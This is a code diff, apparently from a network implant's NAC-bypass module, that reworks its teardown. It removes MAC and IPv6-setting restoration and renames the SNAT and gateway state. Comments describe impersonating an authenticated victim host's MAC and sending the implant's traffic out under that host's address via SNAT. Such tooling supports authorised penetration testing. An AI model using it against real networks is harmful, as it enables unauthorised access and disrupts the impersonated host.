-            # sentence it built read "still wearing X ... instead of X"
-            # and called this implant's **own** restored address "the
-            # downstream host's". Measured on a real bridge.
-            if now is not None:
-                back = now == self._mac_taken.lower()
-            else:
-                back = wrote           # sysfs unreadable: all there is
-            if back:
-                self._mac_taken = None
-            else:
-                self._teardown_left.append(
-                    "%s is wearing %s and not the %s this rung took it from"
-                    % (self.bridge,
-                       now or "an address nothing here can read",
-                       self._mac_taken))
+        # **No MAC to put back, and no bounce.** The bridge keeps its
+        # own MAC now -- `ip link set dev <bridge> address <victim>`
+        # took the authenticated host off the network entirely,
+        # measured at 100% packet loss against 0% either side of it --
+        # so there is nothing here to restore, no `ip link set down`,
+        # and none of the collateral that bounce needed guarding
+        # against: the bridge's own routes, the member devices' IPv6
+        # addresses and their `keep_addr_on_down` settings all stay
+        # where they are. The route ledger below is kept, because
+        # `configure_network`'s `ip route replace default` still
+        # displaces one.
+        self._adopt_displaced("stop")
+
 
         # **And the default routes this sequence displaced, last of the
         # three.** `ip route replace default` deleted one silently and
@@ -2770,75 +2032,18 @@ class NACBypass:
         # Only the legs that replayed are forgotten, so a later stop
         # tries the rest rather than nothing.
         self._route_displaced = kept
-        for device in sorted(self._keep_addr_blind):
-            # **Named, because nothing can put it back.** See the
-            # `_keep_addr_blind` comment in `apply_rewrite_rules`: the
-            # write landed and the read did not, so this rung's `1` is
-            # on that device and its original value is not knowable.
-            if _keep_addr_read(device) == _GONE:
-                continue
-            self._teardown_left.append(
-                "%s carries this rung's keep_addr_on_down=1 and its "
-                "original value could not be read, so this teardown "
-                "cannot put it back: %s's global IPv6 addresses now "
-                "survive a link bounce they did not before"
-                % (_keep_addr_path(device), device))
-        if self._keep_addr_was is not None:
-            # Each device back to **what it was**, which is not the same
-            # value for all of them: an operator who had already raised
-            # it on the bridge and not on its VLAN child is not asking a
-            # teardown to level the two.
-            left = {}
-            for device, was in self._keep_addr_was.items():
-                if was is None:
-                    continue
-                if _keep_addr_read(device) == _GONE:
-                    # **A device that is gone carries nothing of this
-                    # rung's.** Without this the ledger kept it for
-                    # ever: `_keep_addr_write` answers False for a path
-                    # that does not exist, so `_teardown_left` claimed a
-                    # setting on a device nobody can see, `_phase` stayed
-                    # `"failed"` and `_installed` stayed true -- every
-                    # stop from then on answering "failed" about a VLAN
-                    # child an operator or `systemd-networkd` removed
-                    # between two stops. Measured.
-                    #
-                    # **`== _GONE` and not `is None`.** The first fix
-                    # tested for `None`, which `_keep_addr_read` answers
-                    # for *every* `OSError` -- so a device that is there
-                    # but momentarily unreadable (`EACCES` under
-                    # `ProtectKernelTunables`, `EINTR`) was dropped from
-                    # the ledger as well, and the teardown answered
-                    # "torn down" over a `keep_addr_on_down=1` it had
-                    # written and left. That is the same lie this ledger
-                    # exists to prevent, narrowed to a smaller input
-                    # class instead of removed.
-                    logger.info(
-                        "nac_bypass: %s is gone, so this rung's setting on "
-                        "it is not residue this teardown can name", device)
-                    continue
-                if not _keep_addr_write(device, was):
-                    logger.warning(
-                        "nac_bypass: %s could not be put back to %r, so this "
-                        "teardown has left its own setting on %s",
-                        _keep_addr_path(device), was, device)
-                    # The third sibling: its answer was read and warned
-                    # about and still did not reach the verdict.
-                    self._teardown_left.append(
-                        "%s is still this rung's setting and not the %r it "
-                        "had" % (_keep_addr_path(device), was))
-                    left[device] = was
-            # **Only the devices that failed are kept**, which is the
-            # rule the route loop below already follows. This was
-            # `= None` unconditionally, so the first stop was honest --
-            # `failed`, with every device named -- and then threw away
-            # the record of *what to put back*; a second stop answered
-            # `torn-down`, `phase: idle` and "has been torn down" over a
-            # bridge and every VLAN child still carrying this rung's
-            # IPv6 setting, with nothing left that could restore it.
-            # Measured across two stops, and the mutation that deletes
-            # this line survived 476 tests.
-            self._keep_addr_was = left or None
+        # **Nothing to put back here any more.** Two blocks stood in
+        # this place: one naming the devices whose `keep_addr_on_down`
+        # could not be read, and one restoring that setting. Both
+        # existed because this rung bounced the bridge to change its
+        # MAC, and `ip link set <bridge> down` drops the global IPv6
+        # addresses of the bridge and of every device that goes down
+        # with it. The bridge keeps its own MAC now and this sequence
+        # bounces nothing, so there is no setting to raise and none to
+        # restore. `watchdog.restart_bridge` still deletes and re-adds
+        # the bridge, and that hazard is its own; it is not this rung's
+        # to guard.
+
 
         # Re-enable EAPOL forwarding (was not flushed from filter table)
         #
@@ -2887,11 +2092,11 @@ class NACBypass:
         self._installed = False
         # **And the SNAT address is forgotten.** `_drop_own_nat_rules`
         # above has just removed those three rules, so leaving
-        # `_snat_ip` set makes `_own_nat_rules` go on naming rules that
-        # are gone -- which is the thing `_snat_rules`' own docstring
-        # says that ledger exists to prevent, applied to the install
-        # side instead of the teardown side.
-        self._snat_ip = None
+        # `_inbound_ip` set makes `_own_nat_rules` go on naming the two
+        # inbound rules after they are gone -- a teardown that claims
+        # to undo a rule nobody added, which is what that ledger exists
+        # to prevent, read from the install side.
+        self._inbound_ip = None
         logger.info("NAC bypass rules cleared, original MAC restored, bridge transparent")
 
     @property
@@ -2900,8 +2105,9 @@ class NACBypass:
             "phase": self._phase,
             "victim_mac": self.victim_mac,
             "victim_ip": self.victim_ip,
-            "gateway_mac": self.gateway_mac,
-            "gateway_ip": self.gateway_ip,
+            # What DHCP said the router is, which is the only thing
+            # that ever points this implant off the segment.
+            "router": self._route_taken,
             # **What the SNAT rules name, which is not always
             # `victim_ip`.** `configure_network` may refuse the static
             # pair and take a DHCP lease, and then this is None while
@@ -2909,5 +2115,5 @@ class NACBypass:
             # operator reading `victim_ip` alone cannot tell whether
             # this implant's traffic leaves under the host's address or
             # under a lease of its own.
-            "snat_ip": self._snat_ip,
+            "inbound_ip": self._inbound_ip,
         }
